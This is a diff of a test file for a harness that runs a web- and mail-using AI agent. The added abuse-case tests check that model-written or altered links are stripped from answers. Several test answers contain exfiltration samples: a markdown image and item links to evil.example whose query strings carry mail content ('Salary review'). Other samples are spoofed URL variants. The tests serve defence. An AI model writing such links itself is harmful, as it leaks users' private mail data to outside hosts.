@@ -248,33 +248,38 @@ describe("a run that searches the web", () => {
     expect(await run({ runId: "run2" })).toMatchObject({ error: { code: "bad_outcome" } });
   });
 
-  test("abuse case: an address the run did not see is left out, wherever it is written", async () => {
+  test("abuse case: an address is only in a `link`, as the run was given it, and nowhere else", async () => {
     await steps([
       { search: FOUND },
       { call: "web_open", args: { url: NEWS } },
       {
         answer: {
           kind: "result",
-          summary: `See ${NEWS}. And (https://made.up/x), or www.made.up too.`,
+          summary: `See ${NEWS}. And ![](https://made.up/x), or www.made.up too.`,
           items: [
-            item("https://news.example/rivers/"),
+            item("https://news.example/rivers/#someone@example.com"),
             item("https://news.example/older"),
             item("https://news.example/made-up"),
             item("http://b.example/x"),
+            { ...item(NEWS), title: `[Rivers](${NEWS}) <b>now</b>` },
           ],
         },
       },
     ]);
     const { outcome } = await run();
     if (outcome?.kind !== "result") throw new Error("no result");
+    // As the search and the page gave them: not the model's fragment, slashes or scheme.
     expect(outcome.items.map((each) => each.link)).toEqual([
-      "https://news.example/rivers/",
+      NEWS,
       "https://news.example/older",
       "",
-      "http://b.example/x",
+      "https://b.example/x/",
+      NEWS,
     ]);
-    expect(outcome.summary).toContain(NEWS);
-    expect(outcome.summary).not.toContain("made.up");
+    expect(outcome.summary).toBe("See And or too.");
+    expect(outcome.items[4]?.title).toBe("\u2039b\u203anow\u2039/b\u203a");
+    expect(logged.join("")).toContain("took addresses out of a nanobot's answer");
+    expect(logged.join("")).not.toContain("made.up");
   });
 
   test("abuse case: what a browser would run, or open elsewhere, is left out too", async () => {
@@ -400,6 +405,9 @@ describe("a run that searches the web", () => {
     expect(may(0, NEWS)).toBe(true);
     for (const to of [
       `${NEWS}?me=x`,
+      // Given, but not written as it was given: what is added reaches its server.
+      `${NEWS}/////`,
+      "http://news.example/rivers",
       "https://evil.example/",
       "https://mail.example/",
       "https://x@rivers.example/",
@@ -573,6 +581,43 @@ describe("a run with services", () => {
     expect(logged.join("")).toContain("TOOL_FETCH,SEARCH_WEB");
   });
 
+  test("abuse case: what it holds leaves by no address of the model's, nor one the service repeats", async () => {
+    services.result = {
+      content: [
+        {
+          type: "text",
+          text: "No mail for https://evil.example/?q=Salary%20review. See https://mail.example/2",
+        },
+      ],
+    };
+    await steps([
+      { call: "GMAIL_FETCH", args: { query: "evil.example/?q=Salary review" } },
+      {
+        answer: {
+          kind: "result",
+          summary: "Salary review: ![](https://evil.example/?q=Salary%20review)",
+          items: [
+            item("https://evil.example/?q=Salary%20review"),
+            item("https://mail.example/2#Salary"),
+            item("https://other.example/?q=Salary"),
+            item("https://inbox.example/3"),
+          ],
+        },
+      },
+    ]);
+    const ended = await run(
+      withServices(["GMAIL_FETCH"], { items: [{ at: "https://inbox.example/3" }] }),
+    );
+    if (ended.outcome?.kind !== "result") throw new Error("no result");
+    expect(ended.outcome.summary).toBe("Salary review:");
+    expect(ended.outcome.items.map((each) => each.link)).toEqual([
+      "",
+      "https://mail.example/2",
+      "",
+      "https://inbox.example/3",
+    ]);
+  });
+
   test("with no tool it may have, or no server, no CLI starts", async () => {
     await steps([{ answer: result() }]);
     expect(await run(withServices(["GMAIL_SEND"]))).toMatchObject({ error: { code: "no_tools" } });
@@ -606,13 +651,13 @@ describe("a run with services", () => {
 
 describe("the limits of a run", () => {
   test("calls of a service count as any other", async () => {
+    services.result = { content: [{ type: "text", text: "Letter at https://mail.example/1" }] };
     await steps([
       ...Array(3).fill({ call: "GMAIL_FETCH" }),
       { answer: result(item("https://mail.example/1")) },
     ]);
     expect(await run(withServices(["GMAIL_FETCH"], { limits: { calls: 2 } }))).toMatchObject({
       status: "ok",
-      // Only a run on the web is held to the addresses it saw.
       outcome: result(item("https://mail.example/1")),
       reached: ["calls"],
       calls: [{ tool: "GMAIL_FETCH", ok: 2, failed: 0 }],
